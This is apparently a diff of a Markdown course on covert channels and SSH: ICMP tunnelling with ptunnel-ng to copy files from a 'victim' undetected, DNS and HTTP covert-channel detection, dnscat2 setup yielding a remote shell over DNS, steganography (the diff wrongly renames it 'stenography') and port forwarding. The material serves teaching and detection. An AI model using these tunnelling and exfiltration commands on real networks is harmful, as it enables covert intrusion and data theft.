-The -p is the Fully Qualified Domain Name (FQDN) or IP address of the machine running the server.
-
-The -l is the local port we wish to use to access the tunnel.
-
-sudo ptunnel-ng -p159.65.160.169 -l4444
-
-In this case we are setting up our port 4444 to forward to 159.65.160.169.
-
-ptunnel shell1
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/dcc3d5d9-5c88-484f-aeaf-34c03a678890)
 
 SHELL 2: Interactive
+- The second shell is where we will use our tunnel and connect to the victim.
+  - `ssh root@localhost -p 4444`
 
-The second shell is where we will use our tunnel and connect to the victim.
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/4ca71479-d1b6-47e9-b254-ab5fd0a27df8)
 
-ssh root@localhost -p 4444
+- From here we have an SSH session that we can use.
+- However, we can also use the ICMP tunnel to SCP files from the victim.
+  - `scp -P 4444 root@localhost:/root/test.txt`
 
-ptunnel shell2
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/2bca0124-ce61-44ed-8acb-3b93389a5b86)
 
-From here we have an SSH session that we can use.
-
-However, we can also use the ICMP tunnel to SCP files from the victim.
-
-scp -P 4444 root@localhost:/root/test.txt
-
-ptunnel scp
-
-This allows us to exfil data we have stored on the victims machine out of the network without triggering any alerts on files leaving the network.
+- This allows us to exfil data we have stored on the victims machine out of the network without triggering any alerts on files leaving the network.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.4 Detecting Covert Channels with DNS
+---
+### 4.3.4 Detecting Covert Channels with DNS
 DNS can be a great place to hide traffic as it is mostly done between servers and clients and without the knowledge of the user at all. Most people will not take the time to look through DNS traffic because they will assume that it is necessary for your internet browser to find what you are looking for. In other words, "I don’t know how it works, but I know it needs to work". For that reason, DNS is particularly pervasive and is often allowed through network protection devices without scrutiny. I also happens away from the view of the user, just assuming that it is all necessary for proper functionality of user applications.
 
 Now, keep in mind here that most DNS traffic is typically very small which means that any tunneling through DNS traffic would only allow for a very small throughput. In some cases, the message might only allow for one or two characters to be transmitted at a time. If this is the case, keep a sharp eye out for multiple DNS packets with almost nothing in them, but that would be able to send a message when they are all put together.
@@ -586,23 +310,19 @@ There is limit to the size of DNS URL responses. A user can ask (query) as many 
 
 Covert Channels using DNS as a cover can also be used to send low-level instructions within the URL information that is queried or responded to. You would need to look deeper into the packet in order to see and read those instructions.
 
-covertdns
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/1ca8b2ef-1b2a-42bd-840c-94fbad2a4874)
 
 Some possible ways to detect DNS covert channels are:
-
-Size - DNS messages have no defined limit but the typical sizes of DNS messages are usually under 512 bytes UDP payload using IPv4. With a 20-byte IPv4 header and a 8-byte UDP header, this can bring the packet size to 540-bytes. Due to larger address sizes on IPv6, this increased the minimum UDP payload size to 1232-bytes. With a 60-byte IPv6 header and a 8-byte UDP header, this can bring the packet size to 1300-bytes. Pretty standard and easy to predict with those numbers, although slight deviations are possible. If an attacker is using DNS to run their covert channels, packet size fluctuations may be noticable.
-
-Amount - Much like ICMP, DNS is a standard query and response protocol. One query will typically have only one response. Once the query has been responded to, there should not be further requests for the same URL (domain) as the new address will have been cached. A goo way to spot covert channels being ran via DNS is if there are multiple queries and responses for the same domain, or if one query has many responses to it.
-
-Payload - The DNS queries are asking about domain names and how to resolve them to IP addresses in order to look things up using a name that is easily recognizable by humans. That is so we do not have to learn and memorize the IP addresses of all our favorite websites. So the typical response to DNS queries should be the domain name and the corresponding IPv4 or IPv6 addresses in the payload. So if DNS is being used as a covert channel, the payload will look anything but typical.
-
-Unbalanced requests/replies - Imagine if a TCP communication was hidden within UDP messages. TCP by nature can burst and uneven. One TCP request for information can initiate several responses and with an acknowledgement message following each one. Even during slow periods of a TCP remote connection (ssh, rdp, telnet), there will be constant messages to keep the connection 'ALIVE'. When this is done via DNS, you may see one DNS query with many responses. During slow periods you may see a constant stream of queries/responses to maintain the connection. Also, after the normal DNS query and response, you should see a HTTP message to connect to the quieried website. With covert channels, there will be uneven replies and requests but no connection to any site.
+- Size - DNS messages have no defined limit but the typical sizes of DNS messages are usually under 512 bytes UDP payload using IPv4. With a 20-byte IPv4 header and a 8-byte UDP header, this can bring the packet size to 540-bytes. Due to larger address sizes on IPv6, this increased the minimum UDP payload size to 1232-bytes. With a 60-byte IPv6 header and a 8-byte UDP header, this can bring the packet size to 1300-bytes. Pretty standard and easy to predict with those numbers, although slight deviations are possible. If an attacker is using DNS to run their covert channels, packet size fluctuations may be noticable.
+- Amount - Much like ICMP, DNS is a standard query and response protocol. One query will typically have only one response. Once the query has been responded to, there should not be further requests for the same URL (domain) as the new address will have been cached. A goo way to spot covert channels being ran via DNS is if there are multiple queries and responses for the same domain, or if one query has many responses to it.
+- Payload - The DNS queries are asking about domain names and how to resolve them to IP addresses in order to look things up using a name that is easily recognizable by humans. That is so we do not have to learn and memorize the IP addresses of all our favorite websites. So the typical response to DNS queries should be the domain name and the corresponding IPv4 or IPv6 addresses in the payload. So if DNS is being used as a covert channel, the payload will look anything but typical.
+- Unbalanced requests/replies - Imagine if a TCP communication was hidden within UDP messages. TCP by nature can burst and uneven. One TCP request for information can initiate several responses and with an acknowledgement message following each one. Even during slow periods of a TCP remote connection (ssh, rdp, telnet), there will be constant messages to keep the connection 'ALIVE'. When this is done via DNS, you may see one DNS query with many responses. During slow periods you may see a constant stream of queries/responses to maintain the connection. Also, after the normal DNS query and response, you should see a HTTP message to connect to the quieried website. With covert channels, there will be uneven replies and requests but no connection to any site.
 
 An example:
 
 DNS traffic is usually small and easy to recognize as it is just request and reply. A typical pcap involving regular DSN traffic will look like:
 
-gooddns
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/5e9e54b4-6da3-4b33-b06a-328a2da0f899)
 
 In the above example, I have omitted the tcp traffic as well as the ssh, rdp, and telnet traffic. This shows only the DNS queries and responses. You can see a typical DNS query for newegg.com with the response of where to find it. After that, there was HTTP traffic to navigate to the website along with multiple packets for additinoal links found within the HTML prgoramming on the website for if the user wanted to click on a link or picture to shop for the product.
 
@@ -612,7 +332,7 @@ Look at the size of the packets too. Most of them are fairly small. The response
 
 Now, let’s look at a known bad DNS pcap that is using covert channels.
 
-baddns
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/ef79a336-c08e-4583-b112-5b7ba1f75130)
 
 Now, in this example, there is bunch of oddities that might stand out to you. All the packets are mostl unifrom in length which doens’t tell us too much. This attacker did a good job of making sure the packet sizes aren’t too inconspicuous. That means that many more packets would have to be sent to in order to use DNS as their covert channel, which is easy to find too. However, they are all a bit larger than normal.
 
@@ -621,126 +341,74 @@ But the main kicker here is the payload. These packets are all encrypted! There 
 The following packets have been omitted to only show the DNS with covert channels attached.
 
 Some useful tools to combat against (or help creating) Covert channels with DNS are:
-
-OzymanDNS - The OzymanDNS client is just a perl script which encodes and transfers everything it receives on STDIN to it’s destination, via DNS requests. Replys are written to STDOUT. (https://dnstunnel.de/)
-
-NSTX - Nameserver Transfer Protocol - makes it possible to create IP tunnels using DNS queries and replies for IP packet encapsulation where IP traffic other than DNS isn’t possible. (http://savannah.nongnu.org/projects/nstx/)
-
-dns2tcp - a network tool designed to relay TCP connections through DNS traffic…​ The client listen on a predefined TCP port and relays each incoming connection through DNS to the final service. (https://tools.kali.org/maintaining-access/dns2tcp)
-
-iodine - This is a piece of software that lets you tunnel IPv4 data through a DNS server. This can be usable in different situations where internet access is firewalled, but DNS queries are allowed. (https://github.com/yarrick/iodine)
-
-heyoka - a Proof of Concept of an exfiltration tool which uses spoofed DNS requests to create a bidirectional tunnel. It aims to achieve both performance and stealth, and is released under the GPLv2 (http://heyoka.sourceforge.net/)
-
-dnscat2 - designed in the tradition of Netcat and, more recently, Ncat. Basically, it lets two hosts communicate with each other via the DNS protocol. …​ Communicating by DNS is great because the client only needs the ability to talk to a single DNS server, any DNS server on the Internet (with recursion enabled) (https://github.com/iagox86/dnscat2)
+- OzymanDNS - The OzymanDNS client is just a perl script which encodes and transfers everything it receives on STDIN to it’s destination, via DNS requests. Replys are written to STDOUT. (https://dnstunnel.de/)
+- NSTX - Nameserver Transfer Protocol - makes it possible to create IP tunnels using DNS queries and replies for IP packet encapsulation where IP traffic other than DNS isn’t possible. (http://savannah.nongnu.org/projects/nstx/)
+- dns2tcp - a network tool designed to relay TCP connections through DNS traffic…​ The client listen on a predefined TCP port and relays each incoming connection through DNS to the final service. (https://tools.kali.org/maintaining-access/dns2tcp)
+- iodine - This is a piece of software that lets you tunnel IPv4 data through a DNS server. This can be usable in different situations where internet access is firewalled, but DNS queries are allowed. (https://github.com/yarrick/iodine)
+- heyoka - a Proof of Concept of an exfiltration tool which uses spoofed DNS requests to create a bidirectional tunnel. It aims to achieve both performance and stealth, and is released under the GPLv2 (http://heyoka.sourceforge.net/)
+- dnscat2 - designed in the tradition of Netcat and, more recently, Ncat. Basically, it lets two hosts communicate with each other via the DNS protocol. …​ Communicating by DNS is great because the client only needs the ability to talk to a single DNS server, any DNS server on the Internet (with recursion enabled) (https://github.com/iagox86/dnscat2)
 
 
+---
+#### 4.3.4.1 Setting up Covert Channels by using DNSCAT2
+- *Install dnscat2*
+- Server
+  - `sudo apt-get install gcc`
+  - `sudo apt-get install automake`
+  - `sudo apt-get install ruby-dev`
+  - `git clone https://github.com/iagox86/dnscat2.git`
+  - `cd dnscat2/server/`
+  - `sudo gem install bundler`
+  - `sudo bundle install`
+- Client
+  - `sudo apt-get install gcc`
+  - `sudo apt-get install automake`
+  - `git clone https://github.com/iagox86/dnscat2.git`
+  - `cd dnscat2/client/`
+  - `make`
+- *Starting*
+- Server
+  - `ruby ./dnscat2.rb -e open -d host=0.0.0.0,port=53,domain=plaid-jello.com`
 
-References:
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/5aa84e54-1736-4397-b857-1a3635f23dca)
 
+- Client
+  - `./dnscat --dns server=plaid-jello.com,port=53`
 
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/54dd99f0-8094-400d-a341-b308178f04e8)
 
-Instructor Note
-Instructor Notes.
+- *Using*
+- Server
+  - Once a callback has been recieved:
+  - `session -i 1`
+  - `shell`
+  - `ctrl-z`
+  - `window -i 2`
 
-
-
-4.3.4.1 Setting up Covert Channels by using DNSCAT2
-Install dnscat2
-
-Server
-
-sudo apt-get install gcc
-
-sudo apt-get install automake
-
-sudo apt-get install ruby-dev
-
-git clone https://github.com/iagox86/dnscat2.git
-
-cd dnscat2/server/
-
-sudo gem install bundler
-
-sudo bundle install
-
-Client
-
-sudo apt-get install gcc
-
-sudo apt-get install automake
-
-git clone https://github.com/iagox86/dnscat2.git
-
-cd dnscat2/client/
-
-make
-
-Starting
-
-Server
-
-ruby ./dnscat2.rb -e open -d host=0.0.0.0,port=53,domain=plaid-jello.com
-
-dnscat server start
-
-Client
-
-./dnscat --dns server=plaid-jello.com,port=53
-
-dnscat client start
-
-Using
-
-Server
-
-Once a callback has been recieved:
-
-session -i 1
-
-shell
-
-ctrl-z
-
-window -i 2
-
-dnscat shell
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/059c5d90-a370-43ac-bc83-719be2d6e98a)
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.5 Detecting Covert Channels with HTTP
+---
+### 4.3.5 Detecting Covert Channels with HTTP
 Hyper Text Transfer Protocol (HTTP) is another great place to hide Covert channels and information because it’s main job is to reach out into the internet and get something. So it can very convenient to place additional information in the packets that are already going across the network anyways. HTTP will send out a GET request to look at the servers webpage, this is usually hosted on a companys webserver in their DMZ so as not to allow too many people into their internal network (think front of the restaurant, while the main portions of the company are behind their DMZ, or in the kitchen cooking the food).
 
 Once a webserver receives a GET request, they will comply and push out the contents of the webpage to the browser that asked for it. Sometimes this can be a lot of information all at once. Whether it is just a picture, or hyperlinks, or videos, or whatever, there will most likely be a lot of traffic sent from the web server. So it will be large, bursty, and uneven.
 
-httptraffic
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/791f12c7-fdfa-4698-a042-19af73b4c53b)
 
 It may be a bit more difficult to spot covert channels via HTTP because of how HTTP works. Unlike the other protocols we have discussed. So let’s look at our common ways to spot covert channels.
 
 Some possible ways to detect HTTP covert channels are:
-
-Size - can not be used to determine since HTTP traffic will almost always vary is size. It all depends on what the user is looking at. Larger pictures can be sent quickly and downloads can show as enormous sizes. Video is even larger in most cases and will show a huge amount of traffic.
-
-Amount - HTTP traffic is already 'bursty' in nature and so this is also not a very reliable way to check for covert channels. When a website is requested, there is many packets of information that is sent at a quick pace, this is when the website loads up the clients webpage with the HTML file that the company wants them to see. Often, company need to send their pictures in a quick and 'bursty' fashion so that the client can browse and shop by looking at the pictures.
-
-Payloads - Typical HTTP payloads consist of client request messages such as GET, PUT, POST, etc. when asking to go a webpage. They can also receive server response codes depending on the error that it gives (200, 300, 400, etc.) HTTP traffic will also show the requested payload that was asked for, however, it might already be encrypted if they are using HTTPS, making the payload even harder to identify.
-
-Unbalanced Request/Reply - HTTP is a request and reply protocol. It will deliver the webpage that is asked for if it can find it. HTTP receives requests ffor webpages and thn sends responses to theses request, and then the connection is terminated. When a new request is needed, the connection need to be re-established. So it is not unusual to have a giant imbalance. It’s typical for one webpage request to be responded with many responses as the webpage is downloading. However, you can look for a covert channel by following a conversation when you see constant requests/responses while MAINTAINING a constant connection to a remote site.
+- Size - can not be used to determine since HTTP traffic will almost always vary is size. It all depends on what the user is looking at. Larger pictures can be sent quickly and downloads can show as enormous sizes. Video is even larger in most cases and will show a huge amount of traffic.
+- Amount - HTTP traffic is already 'bursty' in nature and so this is also not a very reliable way to check for covert channels. When a website is requested, there is many packets of information that is sent at a quick pace, this is when the website loads up the clients webpage with the HTML file that the company wants them to see. Often, company need to send their pictures in a quick and 'bursty' fashion so that the client can browse and shop by looking at the pictures.
+- Payloads - Typical HTTP payloads consist of client request messages such as GET, PUT, POST, etc. when asking to go a webpage. They can also receive server response codes depending on the error that it gives (200, 300, 400, etc.) HTTP traffic will also show the requested payload that was asked for, however, it might already be encrypted if they are using HTTPS, making the payload even harder to identify.
+- Unbalanced Request/Reply - HTTP is a request and reply protocol. It will deliver the webpage that is asked for if it can find it. HTTP receives requests ffor webpages and thn sends responses to theses request, and then the connection is terminated. When a new request is needed, the connection need to be re-established. So it is not unusual to have a giant imbalance. It’s typical for one webpage request to be responded with many responses as the webpage is downloading. However, you can look for a covert channel by following a conversation when you see constant requests/responses while MAINTAINING a constant connection to a remote site.
 
 An example:
 
 HTTP traffic is usually large and easy to recognize in wireshark. After a typical DNS query and response, there will almost always be a GET request from the website that was just asked for. A typical pcap involving regular HTTP traffic will look like:
 
-goodhttp
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/a40d60ad-5ea7-4c87-8927-0c9ddf4962ae)
 
 In the above PCAP, the DNS traffic has been omitted and is only showing the HTTP and corresponding OCSP (Online Certificate Status Protocol) traffic that goes with it. The conversation began with a GET request for www.malibuboats.com. The browser clearly decided that it is always wakeboarding season, and it’s right. Following the request, the packets shown are receiving the contents of the website that was asked for.
 
@@ -748,77 +416,46 @@ Later, in packet no. 20436, the user clicked a link within the website to naviga
 
 Like this example, most HTTP traffic will look similar when captured in a pcap. Unless already saved, there should be a quick DNS request and response followed by a GET request from the client to the server. After that, there will be packets sent to the browser in order for them to browse and read content and peruse pictures and videos. It should be easy to follow and easy to understand. There should not be any 'keep alive' traffic. But you may have to look into the content of the HTTP to detect covert channels.
 
-badhttp
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/69108f37-0553-4dd1-81e4-936094492485)
 
 In the above example, we had to look into the payload of the HTTP traffic in order to even suspect a problem with the packet. The other layers and headers needed to be crafted properly in order to enter the network. So, like the highlighted packet, the HTTP traffic is asking for a download from a strange IP address that may not be known and not trusted.
 
 Because of the aforementioned reasons, when searching for covert channels via HTTP, it will take longer and be much more resource intensive to find.
 
 Some useful tools to interact with Covert channels with HTTP are:
-
-tunnelshell tool - a program written in C for Linux users that works with a client-server paradigm. The server opens a /bin/sh that clients can access through a virtual tunnel. It works over multiple protocols, including TCP, UDP, ICMP, and RawIP, will work. Moreover, packets can be fragmented to evade firewalls and IDS (https://www.hackingarticles.in/covert-channel-the-hidden-network/)
-
-HTTPTunnel - a tunneling software that can tunnel network connections through restrictive HTTP proxies over pure GET and POST requests (https://github.com/larsbrinkhoff/httptunnel)
-
-SirTunnel - Allws you to expose a host securely via HTTP on a public URL (https://github.com/anderspitman/SirTunnel)
-
-go HTTP tunnel - a reverse tunnel based on HTTP. It enables sharing without the need for a public IP (https://github.com/mmatczuk/go-http-tunnel)
+- tunnelshell tool - a program written in C for Linux users that works with a client-server paradigm. The server opens a /bin/sh that clients can access through a virtual tunnel. It works over multiple protocols, including TCP, UDP, ICMP, and RawIP, will work. Moreover, packets can be fragmented to evade firewalls and IDS (https://www.hackingarticles.in/covert-channel-the-hidden-network/)
+- HTTPTunnel - a tunneling software that can tunnel network connections through restrictive HTTP proxies over pure GET and POST requests (https://github.com/larsbrinkhoff/httptunnel)
+- SirTunnel - Allws you to expose a host securely via HTTP on a public URL (https://github.com/anderspitman/SirTunnel)
+- go HTTP tunnel - a reverse tunnel based on HTTP. It enables sharing without the need for a public IP (https://github.com/mmatczuk/go-http-tunnel)
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.6 Steganography
+---
+### 4.3.6 Stenography
 https://sansorg.egnyte.com/dl/EmWUMdvoVP
 
-Definition: Steganography is the practice of hiding a secret message inside of (or even on top of) something that is not secret. …​ It is a form of covert communication and can involve the use of any medium to hide messages. It’s not a form of cryptography, because it doesn’t involve scrambling data or using a key. While cryptography is about protecting the content of messages, steganography is about concealing their very existence. A good way to think of it is hiding information in other information. If you do not believe that there is anything malicious about a file, most of the time, there is no need to check it.
+Definition: Stenography is the practice of hiding a secret message inside of (or even on top of) something that is not secret. …​ It is a form of covert communication and can involve the use of any medium to hide messages. It’s not a form of cryptography, because it doesn’t involve scrambling data or using a key. While cryptography is about protecting the content of messages, stenography is about concealing their very existence. A good way to think of it is hiding information in other information. If you do not believe that there is anything malicious about a file, most of the time, there is no need to check it.
 
-There are several Modes of steganography. Usually we think of Steganography as hiding a message in a picture, but it is possible to hide a message in most files and transfer it that way.
+There are several Modes of stenography. Usually we think of Stenography as hiding a message in a picture, but it is possible to hide a message in most files and transfer it that way.
+- Injection - Propagation payload or embedded data is place inside the original (unaltered) host cover-text, cover-image, cover-audio or cover-program file. Process will increase the size of the file but must be done in a manner that the native application will not reveal the data. Files with loose compression are ideal as they tend to have more "white-space". Tightly compressed files have less white-space and is more difficult to inject a message.
+  - This is the second most common method used.
+  - This works by adding the message into the comment sections, white spaces, or additional HTML tags of the host file.
+  - Popular files used are:
+    - Image files: BMP, PNG, JPEG, TIFF, and GIF
+    - Audio files: WAV, AU, and MP3
+- Substitution - Replaces what is viewed as an insignificant part of the cover file, but also must survive when processed by any "native" application. Can result in degradation such as aberrations in video or still images, audible noise in sound files or in the case of executables, processing errors or abends.
+  - This is the most common method used.
+  - Commonly be done by modifying the [image pixel colors](https://www.w3schools.com/Colors/colors_rgb.asp) to a color shade brighter or darker than the original.
+  - This is done by using the Least Significant Bit (LSB) method.
+  - An original byte such as 10000000 can be changed to 10000001.
+- Propagation - Using special software to generate a new file. Utilizes a generation engine which when fed the payload produces an output file.
+  - This generally requires a tool of some sort to automatically generate the file.
+  - Possible tools:
+    - StegSecret (http://stegsecret.sourceforge.net/)
+    - HyDEn (https://www.hindawi.com/journals/bmri/2013/634832/)
+    - Spammimic (https://www.spammimic.com/)
+      - = similar to steganography but hides messages in spam emails. (yes, people still click the link)
 
-Injection - Propagation payload or embedded data is place inside the original (unaltered) host cover-text, cover-image, cover-audio or cover-program file. Process will increase the size of the file but must be done in a manner that the native application will not reveal the data. Files with loose compression are ideal as they tend to have more "white-space". Tightly compressed files have less white-space and is more difficult to inject a message.
-
-This is the second most common method used.
-
-This works by adding the message into the comment sections, white spaces, or additional HTML tages of the host file.
-
-Popular files used are:
-
-Image files: BMP, PNG, JPEG, TIFF, and GIF
-
-Audio files: WAV, AU, and MP3
-
-Substitution - Replaces what is viewed as an ingsignificant part of the cover file, but also must survive when processed by any "native" application. Can result in degradation such as aberrations in video or sitll images, audible noise in sound files or in the case of executables, processing errors or abends.
-
-This is the most common mehod used.
-
-Commonly be done by modifying the [image pixel colors](https://www.w3schools.com/Colors/colors_rgb.asp) to a color shade brighter or darder than the original.
-
-This is done by using the Least Significant Bit (LSB) method.
-
-An origial byte such as 10000000 can be changed to 10000001.
-
-Propagation - Using special software to generate a new file. Utilizes a generation engine which when fed the payload produces an output file.
-
-This generally requires a tool of some sort to automatically generate the file.
-
-Possible tools:
-
-StegSecret (http://stegsecret.sourceforge.net/)
-
-HyDEn (https://www.hindawi.com/journals/bmri/2013/634832/)
-
-Spammimic (https://www.spammimic.com/)
-
-= similar to steganography but hides messages in spam emails. (yes, people still click the link)
-
-stego
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/2eff4419-8dd6-4b0c-b988-4e55534b0043)
 
 Detecting Steganography
 
@@ -828,32 +465,18 @@ However, a networking method of detective possible Steganographic changes might 
 
 Therefore, pen testers and attackers morph and modify their procedures to thwart detection. And so the “cat and mouse” game continues: attackers constantly modify tools and techniques, and security analysts constantly look for new signatures and methods.
 
-
-
-References:
-
-https://www.edureka.co/blog/steganography-tutorial
-
-https://www.iana.org/assignments/icmp-parameters/icmp-parameters.xhtml
-
-https://www.ukessays.com/essays/computer-science/steganography-uses-methods-tools-3250.php
-
-https://www.mdpi.com/2076-3417/11/4/1641/pdf
-
-http://www.jucs.org/jucs_25_11/detection_of_size_modulation
-
-https://sansorg.egnyte.com/dl/AIvwIqnhxm/?
-
+References:  
+https://www.edureka.co/blog/steganography-tutorial  
+https://www.iana.org/assignments/icmp-parameters/icmp-parameters.xhtml  
+https://www.ukessays.com/essays/computer-science/steganography-uses-methods-tools-3250.php  
+https://www.mdpi.com/2076-3417/11/4/1641/pdf  
+http://www.jucs.org/jucs_25_11/detection_of_size_modulation  
+https://sansorg.egnyte.com/dl/AIvwIqnhxm/?  
 https://www.w3schools.com/Colors/colors_rgb.asp
 
 
-
-Instructor Note
-Instructor Notes
-
-
-
-4.4 Secure Shell (SSH)
+---
+## 4.4 Secure Shell (SSH)
 https://www.ssh.com/academy/ssh
 
 4.4.1 SSH Basics
@@ -869,100 +492,78 @@ History of the protocol and implementations:
 SSH was developed in 1995 after a password sniffing attack occurred at the University of Technology in Finland. A researcher at the university created SSH1 for himself, which rapidly gained popularity with over 20,000 users by the end of 1995. The creator also founded the SSH Communications Security Corp (SCS) to maintain and develop SSH. That same year, an IETF was drafted describing operation of the SSH1 software and assigned a working group (SECSH). The group submitted a draft for SSH-2.0 in February 1997 which was then released by SCS as a software product with a restrictive license. Due to restrictions many people continued to use SSH1 until OpenSSH was released. OpenSSH came from the OpenBSD project and is based on the last free release of SSH, 1.2.12, but due to the open source community it has been updated regularly and ported to many platforms.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.4.2 Components of SSH Architecture
+---
+### 4.4.2 Components of SSH Architecture
 In order for ssh to work properly between a client and server, several components are required:
 
-Server
+- Server
 Known as sshd in most linux SSH implementations, this allows incoming SSH connections and handles authentication and authorization.
 
-Clients
+- Clients
 This is the program that connects to the SSH server for a request, examples include scp and ssh
 
-Sessions
+- Sessions
 The client and server conversation that begins after successful mutual authentication.
 
-Keys
+- Keys
 There are several keys that are used in SSH:
+  - User Key - Asymmetric Public key created used to identify the user to a server (generated by the user)
+  - Host Key - Asymmetric Public key created to identify a server to a user (generated by an administrator)
+  - Session Key - Symmetric Key created by the client and the server that protects the communication for a particular session
 
-User Key - Asymmetric Public key created used to identify the user to a server (generated by the user)
-
-Host Key - Asymmetric Public key created to identify a server to a user (generated by an administrator)
-
-Session Key - Symmetric Key created by the client and the server that protects the communication for a particular session
-
-Key Generator
+- Key Generator
 Creates user keys and host keys via ssh-keygen
 
-Known-hosts database
+- Known-hosts database
 Collection of host keys that the client and server refer to for mutual authentication.
 
-Agent
+- Agent
 Stores keys in memory as a convenience for users to not input pass-phrases repetitively.
 
-Signer
+- Signer
 This is a program that signs the hostbased authentication packets.
 
-Random Seed
+- Random Seed
 Random data used for entropy in creating pseudo-random numbers
 
-Configuration File
+- Configuration File
 Settings that exist on either the client or server that dictate functionality for ssh or sshd respectively
 
-ssh_architecture
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/624a21b7-0926-44f5-a763-7e057b2cb06c)
 
 Defined in [RFC4251](https://tools.ietf.org/html/rfc4251), there are three major protocols are run on top of TCP to facilitate an SSH Connection:
 
+---
+**SSH Protocol Components**
 
-
-SSH Protocol Components
-
-SSH-TRANS
+- SSH-TRANS
 This can be thought of as the building block that provides initial connection, server authentication, basic encryption, integrity services, and compression if needed. Once this is established, a client has a secure full duplex stream to an authenticated remote peer.
 
-SSH-USERAUTH
+- SSH-USERAUTH
 This component is sent over the SSH-TRANS connection and used to authenticate with the client with the server. During this stage the client learns about format of authentication requests, conditions, and available methods of authentication. SSH uses algorithms in compliance with DSS defined in [FIPS PUB 186-4](https://nvlpubs.nist.gov/nistpubs/fips/nist.fips.186-4.pdf). (RSA, DSA, etc.) Most commonly this will be RSA.
 
-SSH-CONNECT
+- SSH-CONNECT
 This component provides the exciting things over a single pipe that is provided by SSH-TRANS. It includes support for multiple interactive and non-interactive sessions. It multiplexes several channels through the underlying connections to allow for TCP, X, and agent forwarding, terminal handling, remote program execution.
 
-ssh_protocol
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/c8c76408-0824-4254-99c8-ec9938d6d670)
 
 
+---
+**Authentication**
 
-Authentication
-
-How does SSH authenticate a user?
+*How does SSH authenticate a user?*
 
 There are several methods used by SSH for authentication, the following are the most common implementations:
 
-Password Authentication:
+- Password Authentication:
 This is performed with help from the host operating system, which maintains the user and password association. The password must be transmitted to the remote server during authentication. This is the traditional way SSH works in most situations.
 
-Cryptographic Key Authentication:
+- Cryptographic Key Authentication:
 This is performed using the "ssh-keygen" command to generate a public and private key pair. The public key must be installed on the SSH server, while the private key remains on the host machine. It is extremely important to create a pass-phrase when prompted during the key generation process. If this is not performed and the key is stolen, credentials are compromised and anyone can perform actions on behalf of the owner of the key.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5 Port Forwarding
+---
+## 4.5 Port Forwarding
 Port forwarding
 
 Port forwarding is a mechanism in SSH that allows the tunneling of an application port from a client machine to a server. This can also be done in the reverse order. SSH port forwarding is often used to add encryption to legacy applications, provide access to internal network service, and to bypass firewall restrictions. Though port forwarding has legitimate uses, it can also be abused by attackers if not monitored, incorrectly configured, or if poor key management policies are in place. Attackers can use port forwarding through tunnels as a means of data ex-filtration and to hide their tracks by bouncing off several random devices through encrypted tunnels. Akamai has documented the use of IoT devices that are used for this very purpose.
@@ -1025,29 +626,20 @@ f - Requests ssh to go to background just before command execution. When used th
 
 
 
-References:
-
-https://www.ssh.com/academy/ssh/tunneling-example
-
-https://linuxize.com/post/how-to-setup-ssh-tunneling/
-
-https://www.digitalocean.com/community/tutorials/how-to-set-up-ssh-tunneling-on-a-vps
-
-https://www.torproject.org/
+References:  
+https://www.ssh.com/academy/ssh/tunneling-example  
+https://linuxize.com/post/how-to-setup-ssh-tunneling/  
+https://www.digitalocean.com/community/tutorials/how-to-set-up-ssh-tunneling-on-a-vps  
+https://www.torproject.org/  
 
 
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.1 Local Port Forwarding
+---
+### 4.5.1 Local Port Forwarding
 Local Forwarding
 
 Local port forwarding is used to forward a port on a client’s machine to a server machine. An SSH client allocates a local socket to listen for connections, once a connection is received, a secure tunnel is established. The server is then forwarded to the destination and port established in the port forward command issued by the client.
 
-Syntax:
+[Syntax:](https://miro.com/app/board/o9J_klSqCSY=/?moveToWidget=3458764561528602623&cot=10)
 
 $ ssh <username>@<pivot IP> -L <local bind port>:<target IP>:<target port> -NT
 |__________________________||____________________________________________||_____|
@@ -1174,16 +766,8 @@ $ firefox http://localhost:1180
 {Webpage of Blue_DMZ_Host-1}
 
 
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.1.2 Local Port Forward to remote target via server
+---
+#### 4.5.1.2 Local Port Forward to remote target via server
 Local port forwarding to a remote target via a server allows you to establish a secure communication channel between a local client and a service running on a remote target accessible via the server. This can be useful for accessing resources or services that are not directly accessible from your local machine but can be reached through an intermediate server.
 
 
@@ -1267,16 +851,8 @@ $ firefox http://localhost:2280
 {Webpage of Blue_INT_DMZ_Host-1}
 
 
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.1.3 Local Port Forward through a previously established port forward to extend a tunnel
+---
+#### 4.5.1.3 Local Port Forward through a previously established port forward to extend a tunnel
 To extend a tunnel by forwarding a local port through a previously established port forward, you can leverage SSH’s ability to create multiple layers of port forwarding. This method allows you to create a nested or chained set of SSH tunnels, enabling you to access services on remote hosts that are not directly reachable from your local machine.
 
 
@@ -1341,16 +917,8 @@ $ firefox http://localhost:3380
 {Webpage of Blue_Host-1}
 
 
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.5.2 Dynamic Port Forwarding
+---
+### 4.5.2 Dynamic Port Forwarding
 Dynamic Port Forwarding
 Dynamic port forwarding provides the ability to dynamically set up and tear down connections via a proxy to a specified port. This is extremely useful for performing actions on a remote network through tunnels and port forwards that have been previously established. Doing this allows the tools on a client to interact with hosts and services on a remote network dynamically.
 
@@ -1389,17 +957,8 @@ ssh: Initiates an SSH connection from the client (localhost) to a remote server.
 -T: This flag disables pseudo-terminal allocation. This means no interactive shell session will be opened on the remote server.
 
 
-
-References:
-
-
-
-Instructor Note
